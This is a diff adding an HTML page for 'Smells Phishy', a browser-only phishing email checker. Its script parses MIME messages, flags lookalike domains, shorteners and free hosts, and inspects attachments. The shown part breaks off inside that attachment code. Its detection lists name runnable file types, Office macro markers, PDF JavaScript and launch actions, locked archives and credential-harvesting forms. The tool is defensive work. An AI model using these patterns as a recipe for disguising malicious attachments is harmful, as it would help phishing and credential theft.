@@ -1,0 +1,542 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Smells Phishy</title>
+<meta name="claude:search" content="Smells Phishy is a browser-only email safety checker that answers is this email legit. Drop in a saved .eml or Outlook .msg file or paste an email's raw source and it scores how likely the message is legitimate on a red-to-green heat bar, then lists a pass, warn or fail checklist: SPF, DKIM and DMARC results, display-name spoofing, lookalike domains, reply-to tricks, mismatched or risky links, and attachment checks for disguised file types, macros and HTML sign-in forms. Also called a phishing checker, email header analyzer or suspicious email scanner.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Space+Grotesk:wght@500;600;700&display=swap" rel="stylesheet">
+<style>
+/* VOICE work tool: an inspection report for one suspicious email
+   IDEA a lab inspection slip, specimen in on the left, readings and a stamped verdict on the right
+   PICTURE the legitimacy gauge, a heat bar from red to green filled to the score, with the score large
+   COLOUR white ground, black ink, cobalt title strip, pale cobalt zones; red, amber, green only for verdicts
+   TYPE Space Grotesk 600 + Inter
+   LAYOUT strip on top; input column left, report right on a laptop; one column under 880px */
+:root{color-scheme:light dark;--bg:light-dark(#fff,#0a0d18);--ink:light-dark(#0b0d14,#e8ebf5);--mut:light-dark(#4a5066,#a6adc4);--zone:light-dark(#eef2ff,#131a2e);--line:light-dark(#d3d9ee,#27304f);--co:#1240e0;--cot:light-dark(#1240e0,#8aa6ff);--bad:light-dark(#c4102c,#ff6b7a);--mid:light-dark(#9a5600,#ffbb55);--ok:light-dark(#0b7a4b,#44d494)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+html,body{margin:0}
+body{background:var(--bg);color:var(--ink);font:16px/1.55 Inter,system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-family:"Space Grotesk",Inter,sans-serif;font-weight:600;letter-spacing:-.02em;line-height:1.05;margin:0}
+button{font:inherit;cursor:pointer}
+:focus-visible{outline:3px solid var(--cot);outline-offset:2px}
+.band{padding-left:max(5vw,16px);padding-right:max(5vw,16px)}
+.scroll{overflow-x:auto}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<style>
+.strip{background:var(--co);color:#fff;padding-block:22px 20px}
+.strip .in{max-width:1240px;margin:0 auto;display:flex;flex-wrap:wrap;gap:6px 28px;align-items:baseline;justify-content:space-between}
+.strip h1{font-size:clamp(30px,4vw,42px)}
+.strip p{margin:0;max-width:56ch;color:#dfe6ff}
+.strip h1 small{display:block;font:500 17px/1.3 Inter,sans-serif;letter-spacing:0;color:#dfe6ff;margin-top:6px}
+.strip p b{color:#fff;font-weight:600}
+</style>
+<header class="strip band"><div class="in">
+<h1>Smells Phishy<small>Is this email legit? Find out before you click.</small></h1>
+<p>Drop in a saved email and get a legitimacy score with the reasons behind it. <b>Runs entirely in your browser. Nothing is uploaded.</b></p>
+</div></header>
+
+<style>
+main{max-width:1240px;margin:0 auto;padding-block:28px 56px;display:grid;grid-template-columns:minmax(0,330px) minmax(0,1fr);gap:28px;align-items:start}
+@media(max-width:880px){main{grid-template-columns:minmax(0,1fr)}}
+.panel{background:var(--zone);border:1px solid var(--line);border-radius:10px;padding:18px}
+.side{display:grid;gap:16px}
+@media(min-width:881px){.side{position:sticky;top:16px}}
+.drop{display:grid;place-items:center;text-align:center;gap:4px;min-height:150px;padding:18px;border:2px dashed var(--cot);border-radius:10px;background:var(--bg);cursor:pointer;transition:background .2s}
+.drop.over{background:color-mix(in srgb,var(--co) 14%,var(--bg))}
+.drop b{font-family:"Space Grotesk",sans-serif;font-size:21px;font-weight:600}
+.drop span{color:var(--mut);font-size:15px}
+.drop svg{width:44px;height:44px;color:var(--cot)}
+.msg{margin:10px 0 0;font-size:14px;color:var(--bad)}
+.msg:empty{display:none}
+details.paste summary{cursor:pointer;font-weight:600;padding:4px 0;min-height:32px}
+textarea{width:100%;min-height:150px;font:13px/1.4 ui-monospace,Consolas,monospace;padding:10px;border:1px solid var(--line);border-radius:8px;background:var(--bg);color:var(--ink);resize:vertical;margin-top:8px}
+.btn{min-height:44px;padding:0 16px;border-radius:8px;border:1px solid var(--cot);background:var(--bg);color:var(--cot);font-weight:600}
+.btn.solid{background:var(--co);border-color:var(--co);color:#fff;margin-top:10px;width:100%}
+.btn:hover{background:color-mix(in srgb,var(--co) 10%,var(--bg))}
+.btn.solid:hover{background:#0d33b8}
+.samples p{margin:0 0 8px;font-weight:600}
+.samples div{display:flex;flex-wrap:wrap;gap:8px}
+.samples .btn{flex:1 1 auto}
+.how h2{font-size:19px;margin-bottom:8px}
+.how dl{margin:0;display:grid;gap:8px;font-size:14px}
+.how dt{font-weight:600}
+.how dd{margin:0;color:var(--mut)}
+.how .warn{margin:12px 0 0;font-size:14px;padding-top:10px;border-top:1px solid var(--line)}
+</style>
+<main class="band">
+<div class="side">
+  <section class="panel" aria-label="Load an email">
+    <label class="drop" id="drop" for="file">
+      <svg viewBox="0 0 48 48" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linejoin="round" aria-hidden="true"><rect x="6" y="11" width="36" height="26" rx="3"/><path d="M6 14l18 13 18-13"/><path d="M24 2v9M20 7l4 4 4-4" stroke-linecap="round"/></svg>
+      <b>Drop a .eml or .msg file here</b>
+      <span>or click to choose one</span>
+    </label>
+    <input type="file" id="file" accept=".eml,.txt,.msg,message/rfc822" hidden>
+    <p class="msg" id="msg" role="status"></p>
+    <details class="paste" id="pastebox">
+      <summary>Paste the raw source instead</summary>
+      <textarea id="raw" spellcheck="false" placeholder="Paste the full original message, starting at the first header line (Return-Path:, Received:, From: ...)"></textarea>
+      <button class="btn solid" id="go" type="button">Check pasted source</button>
+    </details>
+  </section>
+  <section class="panel samples" aria-label="Sample emails">
+    <p>Try a sample</p>
+    <div><button class="btn" data-s="phish" type="button">Phishing</button><button class="btn" data-s="sus" type="button">Suspicious</button><button class="btn" data-s="clean" type="button">Clean</button></div>
+  </section>
+  <section class="panel how">
+    <h2>Getting the original email</h2>
+    <dl>
+      <dt>Gmail</dt><dd>Open the email, ⋮ menu, Download message. Or Show original, then Copy to clipboard and paste above.</dd>
+      <dt>Outlook on the web or new Outlook</dt><dd>Open the email, ⋯ menu, then Save as or Download. Choose .eml if asked.</dd>
+      <dt>Classic Outlook</dt><dd>Drag the email from your inbox onto your desktop to save a .msg file, then drop that file here.</dd>
+      <dt>A client's email</dt><dd>Ask them to forward it as an attachment. A normal forward replaces the original headers.</dd>
+    </dl>
+    <p class="warn">Don't double-click a saved suspicious .eml. That opens it in your mail app just like the original.</p>
+  </section>
+</div>
+
+<style>
+.report{display:grid;gap:22px}
+.verdict{border:1px solid var(--line);border-radius:12px;padding:22px clamp(16px,3vw,28px) 20px;background:var(--bg);--vc:var(--mut)}
+.verdict.bad{--vc:var(--bad)}.verdict.mid{--vc:var(--mid)}.verdict.ok{--vc:var(--ok)}
+.vtop{display:flex;flex-wrap:wrap;justify-content:space-between;align-items:flex-end;gap:10px 24px}
+.vlab{font-family:"Space Grotesk",sans-serif;font-size:clamp(26px,3.4vw,38px);font-weight:600;letter-spacing:-.02em;line-height:1.05;color:var(--vc);margin:0}
+.vsub{margin:6px 0 0;color:var(--mut);overflow-wrap:anywhere}
+.pct{font-family:"Space Grotesk",sans-serif;font-weight:700;color:var(--vc);line-height:.9;white-space:nowrap}
+.pct span{font-size:clamp(60px,9vw,96px);letter-spacing:-.04em}
+.pct small{font-size:20px;font-weight:600;margin-left:4px}
+.gauge{--p:0;position:relative;height:38px;margin:20px 0 8px}
+.gauge .track,.gauge .fill{position:absolute;inset:0;border-radius:8px;background:linear-gradient(90deg,#e0243a 0%,#ec5a2c 28%,#f2a31b 55%,#8cc63f 78%,#16a05c 100%)}
+.gauge .track{opacity:.16}
+.gauge .fill{clip-path:inset(0 calc(100% - var(--p) * 1%) 0 0 round 8px);transition:clip-path .9s cubic-bezier(.2,.7,.2,1)}
+.gauge .tick{position:absolute;top:-6px;bottom:-6px;width:4px;margin-left:-2px;border-radius:2px;background:var(--ink);left:calc(var(--p) * 1%);transition:left .9s cubic-bezier(.2,.7,.2,1)}
+.scale{display:grid;grid-template-columns:45fr 30fr 25fr;font-size:13px;color:var(--mut)}
+.scale span{border-left:1px solid var(--line);padding-left:6px}
+.why{margin:18px 0 0;padding:0;list-style:none;display:grid;gap:8px}
+.why li{padding-left:22px;position:relative}
+.why li::before{content:"";position:absolute;left:4px;top:.55em;width:9px;height:9px;border-radius:50%;background:var(--vc)}
+.conf{margin:14px 0 0;padding:10px 12px;border-radius:8px;background:var(--zone);font-size:14px}
+.conf:empty{display:none}
+</style>
+<div class="report" id="report">
+  <section class="verdict" id="verdict" aria-live="polite">
+    <div class="vtop">
+      <div><p class="vlab" id="vlab">Waiting for an email</p><p class="vsub" id="vsub">Drop a file or pick a sample.</p></div>
+      <p class="pct" aria-label="Legitimacy score"><span id="pct">–</span><small>% legit</small></p>
+    </div>
+    <div class="gauge" id="gauge" role="img" aria-label="Legitimacy gauge"><div class="track"></div><div class="fill"></div><div class="tick"></div></div>
+    <div class="scale"><span>Likely malicious</span><span>Suspicious</span><span>Looks legit</span></div>
+    <ul class="why" id="why"></ul>
+    <p class="conf" id="conf"></p>
+  </section>
+
+<style>
+.sec h2{font-size:24px;margin-bottom:4px}
+.sec .lede{margin:0 0 12px;color:var(--mut);font-size:15px}
+table{width:100%;border-collapse:collapse;font-size:15px}
+th,td{text-align:left;vertical-align:top;padding:10px 10px;border-bottom:1px solid var(--line)}
+thead th{font-size:13px;color:var(--mut);font-weight:600;border-bottom:2px solid var(--ink)}
+tr.grp th{background:var(--zone);font-family:"Space Grotesk",sans-serif;font-size:16px;padding:8px 10px;color:var(--cot)}
+td.k{font-weight:600;white-space:nowrap}
+td.v{overflow-wrap:anywhere}
+.chip{display:inline-flex;align-items:center;gap:6px;font-size:13px;font-weight:600;padding:2px 10px 2px 4px;border-radius:999px;white-space:nowrap;border:1px solid currentColor}
+.chip b{display:grid;place-items:center;width:18px;height:18px;border-radius:50%;background:currentColor;font-size:11px}
+.chip b{color:var(--bg)}
+.chip.pass{color:var(--ok)}.chip.warn{color:var(--mid)}.chip.fail{color:var(--bad)}.chip.info{color:var(--cot)}.chip.na{color:var(--mut)}
+.url{font:13px/1.45 ui-monospace,Consolas,monospace;overflow-wrap:anywhere}
+.flags{margin:0;padding:0;list-style:none;display:grid;gap:4px}
+.flags li{font-size:14px}
+.att{border:1px solid var(--line);border-radius:10px;padding:14px 16px;display:grid;gap:8px}
+.att + .att{margin-top:12px}
+.att h3{font-size:18px;overflow-wrap:anywhere}
+.att .meta{margin:0;color:var(--mut);font-size:14px}
+.hash{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
+.hash code{font:12px ui-monospace,Consolas,monospace;overflow-wrap:anywhere;flex:1 1 220px}
+.hash .btn{min-height:36px;font-size:14px;padding:0 12px}
+.hash a{font-size:14px;color:var(--cot);font-weight:600}
+pre.body{white-space:pre-wrap;overflow-wrap:anywhere;font:14px/1.5 Inter,system-ui,sans-serif;background:var(--zone);padding:14px;border-radius:8px;max-height:420px;overflow:auto;margin:10px 0 0}
+details.sec summary{cursor:pointer;font-family:"Space Grotesk",sans-serif;font-size:20px;font-weight:600;min-height:32px}
+.empty{color:var(--mut);margin:0}
+@media(max-width:600px){table{font-size:14px}th,td{padding:8px 4px}.stack thead{display:none}.stack tr{display:grid;padding-block:8px;border-bottom:1px solid var(--line)}.stack td{display:grid;grid-template-columns:5.5em minmax(0,1fr);gap:10px;border:0;padding:3px 0}.stack td::before{content:attr(data-l);color:var(--mut);font-size:13px}.stack tr.grp{display:table-row;border:0}td.k{white-space:normal}}
+</style>
+  <section class="sec">
+    <h2>Checklist</h2>
+    <p class="lede" id="tally">Each check feeds the score. Failures count most.</p>
+    <div class="scroll"><table class="stack"><thead><tr><th>Check</th><th>Result</th><th>Details</th></tr></thead><tbody id="checks"></tbody></table></div>
+  </section>
+
+  <section class="sec">
+    <h2>Who sent it</h2>
+    <p class="lede">The addresses that matter, pulled from the headers.</p>
+    <table><tbody id="info"></tbody></table>
+  </section>
+
+  <section class="sec">
+    <h2>Links</h2>
+    <p class="lede">Destinations are shown defanged (hxxp, [.]) so they can't be clicked.</p>
+    <div id="links"></div>
+  </section>
+
+  <section class="sec">
+    <h2>Attachments</h2>
+    <p class="lede">Inspected as raw bytes. Nothing is opened or run. The VirusTotal link shares only the file's fingerprint, never the file.</p>
+    <div id="atts"></div>
+  </section>
+
+  <details class="sec">
+    <summary>Message text, shown as plain text</summary>
+    <pre class="body" id="body"></pre>
+  </details>
+</div>
+</main>
+
+<script>
+{
+/* ---------- decoding helpers ---------- */
+const binStr=u=>{let s='';for(let i=0;i<u.length;i+=8192)s+=String.fromCharCode.apply(null,u.subarray(i,i+8192));return s};
+const toBytes=s=>{for(let i=0;i<s.length;i++)if(s.charCodeAt(i)>255)return new TextEncoder().encode(s);const u=new Uint8Array(s.length);for(let i=0;i<s.length;i++)u[i]=s.charCodeAt(i);return u};
+const dec=(u,cs)=>{cs=(cs||'utf-8').toLowerCase();try{return new TextDecoder(cs).decode(u)}catch(e){return new TextDecoder('utf-8').decode(u)}};
+const b64=s=>{s=s.replace(/[^A-Za-z0-9+/]/g,'');if(s.length%4===1)s=s.slice(0,-1);s+='='.repeat((4-s.length%4)%4);try{return toBytes(atob(s))}catch(e){return new Uint8Array()}};
+const qp=s=>{s=s.replace(/=\r?\n/g,'');const o=[];for(let i=0;i<s.length;i++){const h=s.substr(i+1,2);if(s[i]==='='&&/^[0-9A-Fa-f]{2}$/.test(h)){o.push(parseInt(h,16));i+=2}else{const c=s.charCodeAt(i);if(c<256)o.push(c);else for(const b of new TextEncoder().encode(s[i]))o.push(b)}}return new Uint8Array(o)};
+const fixHdr=v=>{if(/[\x80-\xff]/.test(v)&&!/[^\x00-\xff]/.test(v)){try{v=new TextDecoder('utf-8',{fatal:true}).decode(toBytes(v))}catch(e){}}
+  return v.replace(/(=\?[^?]+\?[bq]\?[^?]*\?=)\s+(?==\?)/gi,'$1').replace(/=\?([^?*]+)(?:\*[^?]*)?\?([bq])\?([^?]*)\?=/gi,(m,cs,e,t)=>{try{return dec(e.toLowerCase()==='b'?b64(t):qp(t.replace(/_/g,' ')),cs)}catch(x){return m}})};
+const ent=s=>s.replace(/&(#x[0-9a-f]+|#\d+|amp|lt|gt|quot|apos|nbsp);/gi,(m,e)=>{e=e.toLowerCase();if(e[0]==='#'){try{return String.fromCodePoint(e[1]==='x'?parseInt(e.slice(2),16):+e.slice(1))}catch(x){return ''}}return {amp:'&',lt:'<',gt:'>',quot:'"',apos:"'",nbsp:' '}[e]});
+const strip=h=>ent(h.replace(/<(script|style|head|title)\b[\s\S]*?<\/\1>/gi,' ').replace(/<br\s*\/?>|<\/(p|div|tr|li|h\d|table)>/gi,'\n').replace(/<[^>]+>/g,' ')).replace(/[ \t ]+/g,' ').replace(/ *\n */g,'\n').replace(/\n{3,}/g,'\n\n').trim();
+
+/* ---------- MIME parsing ---------- */
+const parseHeaders=t=>{const o=[];for(const l of t.split('\n')){if(/^[ \t]/.test(l)&&o.length)o[o.length-1][1]+=' '+l.trim();else{const i=l.indexOf(':');if(i>0)o.push([l.slice(0,i).trim().toLowerCase(),l.slice(i+1).trim()])}}return o.map(([k,v])=>[k,fixHdr(v)])};
+const params=v=>{const o={},ext={};const parts=(v||'').match(/(?:[^;"]|"(?:[^"\\]|\\.)*")+/g)||[];o._=(parts[0]||'').trim().toLowerCase();
+  for(const p of parts.slice(1)){const i=p.indexOf('=');if(i<0)continue;const k=p.slice(0,i).trim().toLowerCase(),val=p.slice(i+1).trim().replace(/^"|"$/g,'');
+    const m=k.match(/^([^*]+)\*(?:(\d+)\*?|)$/)||k.match(/^([^*]+)(?:\*(\d+))(\*)?$/);
+    if(k.includes('*')&&m){const enc=k.endsWith('*');(ext[m[1]]=ext[m[1]]||[])[+(m[2]||0)]={v:val,enc};continue}
+    o[k]=fixHdr(val)}
+  for(const k in ext){let cs='utf-8',s='';ext[k].forEach((g,i)=>{if(!g)return;let v=g.v;if(g.enc){if(i===0){const mm=v.match(/^([^']*)'[^']*'(.*)$/);if(mm){cs=mm[1]||cs;v=mm[2]}}try{v=dec(toBytes(unescape(v)),cs)}catch(x){}}s+=v});o[k]=s}
+  return o};
+const parseEntity=(raw,depth=0)=>{raw=raw.replace(/\r\n?/g,'\n');let head='',body=raw;
+  if(/^[\x21-\x39\x3b-\x7e]+:/.test(raw)){const i=raw.indexOf('\n\n');head=i<0?raw:raw.slice(0,i);body=i<0?'':raw.slice(i+2)}
+  const hs=parseHeaders(head);const get=n=>(hs.find(h=>h[0]===n)||[])[1]||'';const ct=params(get('content-type')||'text/plain');
+  const n={hs,get,type:ct._||'text/plain',ct,cd:params(get('content-disposition')),cte:get('content-transfer-encoding').toLowerCase().trim(),kids:[],raw:''};
+  if(n.type.startsWith('multipart/')&&ct.boundary&&depth<20){const b='--'+ct.boundary;let cur=null;const out=[];
+    for(const l of body.split('\n')){const t=l.replace(/\s+$/,'');if(t===b){if(cur)out.push(cur.join('\n'));cur=[]}else if(t===b+'--'){if(cur)out.push(cur.join('\n'));cur=null;break}else if(cur)cur.push(l)}
+    if(cur)out.push(cur.join('\n'));n.kids=out.map(c=>parseEntity(c,depth+1))}
+  else n.raw=body;return n};
+const leaves=n=>n.kids.length?n.kids.flatMap(leaves):[n];
+const bytesOf=n=>n.cte==='base64'?b64(n.raw):n.cte==='quoted-printable'?qp(n.raw):toBytes(n.raw);
+const fname=n=>n.cd.filename||n.ct.name||'';
+const isAtt=n=>n.cd._==='attachment'||!!fname(n)||!/^(text\/(plain|html)|multipart\/)/.test(n.type);
+
+/* ---------- domains ---------- */
+const SLD2=new Set(['co.uk','org.uk','ac.uk','gov.uk','me.uk','com.au','net.au','org.au','gov.au','co.nz','co.jp','com.br','com.mx','co.za','co.in','com.cn','com.sg','co.kr','com.tr','com.ar']);
+const org=h=>{h=(h||'').toLowerCase().replace(/\.$/,'');const p=h.split('.');if(p.length<=2)return h;return SLD2.has(p.slice(-2).join('.'))?p.slice(-3).join('.'):p.slice(-2).join('.')};
+const addr=v=>{v=v||'';const m=v.match(/<\s*([^<>\s]+@[^<>\s]+)\s*>/)||v.match(/([^\s<>",;()]+@[^\s<>",;()]+)/);const a=m?m[1].toLowerCase():'';
+  let name=/<[^>]*>/.test(v)?v.replace(/<[^>]*>\s*$/,'').trim().replace(/^"|"$/g,'').trim():((v.match(/\(([^)]*)\)/)||[])[1]||'');
+  if(name.toLowerCase()===a)name='';const dom=(a.split('@')[1]||'').replace(/[^a-z0-9.-]/g,'');return {name,a,dom,org:dom?org(dom):''}};
+const FREE=new Set(['gmail.com','googlemail.com','outlook.com','hotmail.com','live.com','msn.com','yahoo.com','ymail.com','aol.com','icloud.com','me.com','proton.me','protonmail.com','gmx.com','gmx.net','mail.com','yandex.com','zoho.com','tutanota.com']);
+const B=(n,kw,l,d)=>({n,kw:new RegExp('\\b('+kw+')\\b','i'),l,d});
+const BR=[B('Microsoft','microsoft|office ?365|microsoft ?365|outlook|onedrive|sharepoint',['microsoft','office365','microsoft365','onedrive','sharepoint','outlook'],['microsoft.com','office.com','office365.com','microsoftonline.com','microsoft365.com','sharepointonline.com','sharepoint.com','outlook.com','live.com','onedrive.com','skype.com','azure.com','windows.com','bing.com']),
+B('PayPal','paypal',['paypal'],['paypal.com','paypal.me']),B('Apple','apple|icloud|itunes',['apple','icloud','itunes'],['apple.com','icloud.com']),
+B('Amazon','amazon|aws',['amazon'],['amazon.com','amazon.ca','amazon.co.uk','amazonses.com','amazonaws.com']),B('Google','google|gmail',['google'],['google.com','youtube.com','googlemail.com']),
+B('DocuSign','docusign',['docusign'],['docusign.net','docusign.com']),B('Dropbox','dropbox',['dropbox'],['dropbox.com','dropboxmail.com']),B('Netflix','netflix',['netflix'],['netflix.com']),
+B('FedEx','fedex',['fedex'],['fedex.com']),B('UPS','ups',['ups'],['ups.com']),B('USPS','usps',['usps'],['usps.com']),B('DHL','dhl',['dhl'],['dhl.com','dhl.de']),
+B('Wells Fargo','wells ?fargo',['wellsfargo'],['wellsfargo.com']),B('Chase','chase bank|jpmorgan',['jpmorgan','chasebank'],['chase.com','jpmorgan.com']),B('Bank of America','bank ?of ?america|bofa',['bankofamerica'],['bankofamerica.com','bofa.com']),
+B('IRS','irs|internal revenue',['irs'],['irs.gov']),B('LinkedIn','linkedin',['linkedin'],['linkedin.com']),B('Adobe','adobe',['adobe'],['adobe.com']),B('Zoom','zoom',['zoom'],['zoom.us','zoom.com']),
+B('Intuit','intuit|quickbooks|turbotax',['intuit','quickbooks'],['intuit.com','quickbooks.com']),B('Geek Squad','geek ?squad',['geeksquad'],['bestbuy.com','geeksquad.com']),
+B('Norton','norton|lifelock',['norton'],['norton.com','nortonlifelock.com']),B('McAfee','mcafee',['mcafee'],['mcafee.com']),B('Coinbase','coinbase',['coinbase'],['coinbase.com']),
+B('Venmo','venmo',['venmo'],['venmo.com']),B('Facebook','facebook|instagram',['facebook','instagram'],['facebook.com','facebookmail.com','instagram.com','meta.com']),
+B('Steam','steam|valve',['steampowered','steamcommunity'],['steampowered.com','steamcommunity.com','valvesoftware.com']),B('Discord','discord',['discord'],['discord.com','discord.gg','discordapp.com']),B('Epic Games','epic games',['epicgames'],['epicgames.com'])];
+const legit=(b,h)=>b.d.some(d=>h===d||h.endsWith('.'+d));
+const lev=(a,b)=>{const d=Array.from({length:b.length+1},(_,i)=>i);for(let i=1;i<=a.length;i++){let p=d[0];d[0]=i;for(let j=1;j<=b.length;j++){const t=d[j];d[j]=Math.min(d[j]+1,d[j-1]+1,p+(a[i-1]===b[j-1]?0:1));p=t}}return d[b.length]};
+const CONF=[[/rn/g,'m'],[/vv/g,'w'],[/0/g,'o'],[/1/g,'l'],[/3/g,'e'],[/5/g,'s'],[/4/g,'a']];
+const norm=t=>CONF.reduce((s,[r,c])=>s.replace(r,c),t);
+const look=h=>{h=(h||'').toLowerCase();if(!h)return null;const toks=h.split(/[.-]/);
+  for(const b of BR){if(legit(b,h))continue;for(const L of b.l)for(const t of toks){if(t===L)return {b,kind:'brand'};const n=norm(t);
+    if(n===L||n.replace(/i/g,'l')===L.replace(/i/g,'l'))return {b,kind:'typo'};
+    if(L.length>=6&&t.length>=5&&lev(n,L)===1)return {b,kind:'typo'};
+    if(t.length>L.length&&t.startsWith(L)&&/^(secure|support|login|verify|account|online|help|service|billing|update|team|alert|mail|security|signin)/.test(t.slice(L.length)))return {b,kind:'brand'}}}
+  if(/(^|\.)xn--/.test(h))return {b:null,kind:'puny'};return null};
+const SHORT=new Set(['bit.ly','tinyurl.com','t.co','goo.gl','ow.ly','is.gd','buff.ly','rebrand.ly','cutt.ly','shorturl.at','rb.gy','tiny.cc','s.id','t.ly','v.gd','lnkd.in','qrco.de']);
+const FREEHOST=['firebasestorage.googleapis.com','storage.googleapis.com','web.app','firebaseapp.com','r2.dev','pages.dev','workers.dev','netlify.app','vercel.app','github.io','glitch.me','weebly.com','wixsite.com','blogspot.com','sites.google.com','000webhostapp.com','ngrok.io','ngrok-free.app','ipfs.io','dweb.link','square.site','godaddysites.com','webflow.io','typedream.app','forms.gle','jotform.com','formstack.com'];
+
+/* ---------- attachment inspection ---------- */
+const u16=(u,o)=>u[o]|u[o+1]<<8;
+const zipEntries=u=>{const out=[];const scan=(sig,fo,no,ho)=>{for(let i=0;i+ho<=u.length;i++){if(u[i]===0x50&&u[i+1]===0x4b&&u[i+2]===sig&&u[i+3]===sig+1){const nl=u16(u,i+no);out.push({name:dec(u.subarray(i+ho,i+ho+nl)),enc:!!(u16(u,i+fo)&1)});i+=ho+nl-1}}};
+  scan(1,8,28,46);if(!out.length)scan(3,6,26,30);return out};
+const sniff=u=>{const s=binStr(u.subarray(0,8)),h=binStr(u.subarray(0,1024)).toLowerCase();
+  if(s.startsWith('MZ'))return ['Windows program','exe'];if(s.startsWith('PK\x03\x04')||s.startsWith('PK\x05\x06'))return ['ZIP container','zip'];
+  if(s.startsWith('\xD0\xCF\x11\xE0'))return ['Office 97–2003 (OLE) file','ole'];if(s.startsWith('%PDF'))return ['PDF','pdf'];
+  if(s.startsWith('Rar!'))return ['RAR archive','arc'];if(s.startsWith('7z\xBC\xAF'))return ['7-Zip archive','arc'];if(s.startsWith('\x1F\x8B'))return ['GZIP archive','arc'];
+  if(s.startsWith('L\0\0\0'))return ['Windows shortcut','lnk'];if(s.startsWith('\x89PNG'))return ['PNG image','img'];if(s.startsWith('\xFF\xD8\xFF'))return ['JPEG image','img'];if(s.startsWith('GIF8'))return ['GIF image','img'];
+  if(s.startsWith('{\\rtf'))return ['RTF document','rtf'];if(u.length>0x8006&&binStr(u.subarray(0x8001,0x8006))==='CD001')return ['Disk image (ISO)','iso'];
+  if(/<svg\b/.test(h)&&!/<html\b/.test(h))return ['SVG image','svg'];if(/<(!doctype html|html|script|form|body|iframe|meta)\b/.test(h))return ['HTML page','html'];
+  if(/^[\x09\x0a\x0d\x20-\x7e]*$/.test(binStr(u.subarray(0,256))))return ['Plain text','txt'];return ['Unknown binary','bin']};
+const EXPK={exe:'exe',dll:'exe',scr:'exe',com:'exe',zip:'zip',docx:'zip',xlsx:'zip',pptx:'zip',docm:'zip',xlsm:'zip',pptm:'zip',odt:'zip',jar:'zip',apk:'zip',doc:'ole',xls:'ole',ppt:'ole',msg:'ole',msi:'ole',pdf:'pdf',rar:'arc','7z':'arc',gz:'arc',lnk:'lnk',png:'img',jpg:'img',jpeg:'img',gif:'img',rtf:'rtf',iso:'iso',html:'html',htm:'html',svg:'svg',txt:'txt',csv:'txt'};
+const HIGH=new Set('exe scr com pif bat cmd js jse vbs vbe wsf wsh hta ps1 msi msix lnk iso img vhd vhdx jar cpl reg appx appinstaller one xll chm iqy slk url settingcontent-ms'.split(' '));
+const HTMLX=new Set(['html','htm','shtml','xhtml','mht','mhtml']),MACRO=new Set(['docm','xlsm','pptm','dotm','xlam','potm','ppsm']),ARC=new Set(['zip','rar','7z','gz','tar','cab','tgz']);
+const DANGER=new Set(['exe','lnk','html','svg','iso']);
+const sha=async u=>{try{const d=await crypto.subtle.digest('SHA-256',u);return [...new Uint8Array(d)].map(b=>b.toString(16).padStart(2,'0')).join('')}catch(e){return ''}};
+const inspect=async n=>{const u=bytesOf(n);const name=fname(n)||'(unnamed '+n.type+')';const ext=((name.match(/\.([a-z0-9-]{1,20})$/i)||[])[1]||'').toLowerCase();
+  const [kind,k]=sniff(u);const f=[];const F=(row,st,txt,pen)=>f.push({row,st,txt,pen});
+  if(/[‮‭]/.test(name))F('type','fail','The name hides its real extension with a right-to-left character.',40);
+  const dx=name.match(/\.(pdf|docx?|xlsx?|pptx?|jpe?g|png|txt|csv)\s*\.([a-z0-9-]+)$/i);
+  if(dx&&!/^(pdf|docx?|xlsx?|pptx?|jpe?g|png|txt|csv)$/i.test(dx[2]))F('type','fail','Double extension: the name pretends to be a .'+dx[1].toLowerCase()+' but ends in .'+ext+'.',35);
+  if(HIGH.has(ext))F('type','fail','.'+ext+' files can run code on your computer.',40);
+  else if(HTMLX.has(ext))F('type','fail','HTML attachments are a favorite way to deliver fake sign-in pages.',35);
+  else if(MACRO.has(ext))F('type','fail','Macro-enabled Office file.',30);
+  else if(ext==='svg')F('type','warn','SVG images can carry script and are used in phishing.',15);
+  else if(ARC.has(ext))F('type','warn','Archives can hide their contents from scanners.',10);
+  const want=EXPK[ext];
+  if(want&&want!==k&&!(k==='txt'&&['html','svg','csv'].includes(ext))&&!(want==='txt'&&k==='html'&&false)&&k!=='bin')F('real',DANGER.has(k)?'fail':'warn','Named .'+ext+' but it is really a '+kind+'.',DANGER.has(k)?40:12);
+  if(!ext&&DANGER.has(k))F('real','fail','No extension, but it is really a '+kind+'.',35);
+  if(k==='zip'){const es=zipEntries(u);if(es.some(e=>e.enc))F('inside','fail','Password-protected archive. Scanners can\'t see inside, a classic malware trick.',30);
+    if(es.some(e=>/vbaProject\.bin$/i.test(e.name)))F('inside','fail','Contains Office macros.',35);
+    const bad=es.filter(e=>{const x=(e.name.match(/\.([a-z0-9-]+)$/i)||[])[1]?.toLowerCase()||'';return HIGH.has(x)||HTMLX.has(x)||MACRO.has(x)});
+    if(bad.length)F('inside','fail','Inside the archive: '+bad.slice(0,4).map(e=>e.name).join(', ')+'.',40);
+    else if(ARC.has(ext)&&es.length)F('inside','info','Contains: '+es.slice(0,6).map(e=>e.name).join(', ')+(es.length>6?' and '+(es.length-6)+' more':'')+'.',0)}
+  if(k==='ole'){const s=binStr(u);if(/_VBA_PROJECT|_\0V\0B\0A\0_\0P\0R\0O\0J|M\0a\0c\0r\0o\0s\0/.test(s))F('inside','fail','Contains Office macros.',35)}
+  if(k==='pdf'){const s=binStr(u);if(/\/JavaScript|\/JS\b/.test(s))F('inside','fail','The PDF contains JavaScript.',25);if(/\/Launch\b/.test(s))F('inside','fail','The PDF can launch other programs.',30);
+    if(/\/EmbeddedFile/.test(s))F('inside','warn','Other files are embedded inside the PDF.',12);const nu=(s.match(/\/URI\b/g)||[]).length;if(nu)F('inside','warn','Contains '+nu+' link'+(nu>1?'s':'')+'. PDF phishing is often one big "View document" button.',6)}
+  if(k==='html'||k==='svg'){const t=dec(u).toLowerCase();if(/<form\b/.test(t))F('inside','fail','Contains a form that can send what you type somewhere.',30);
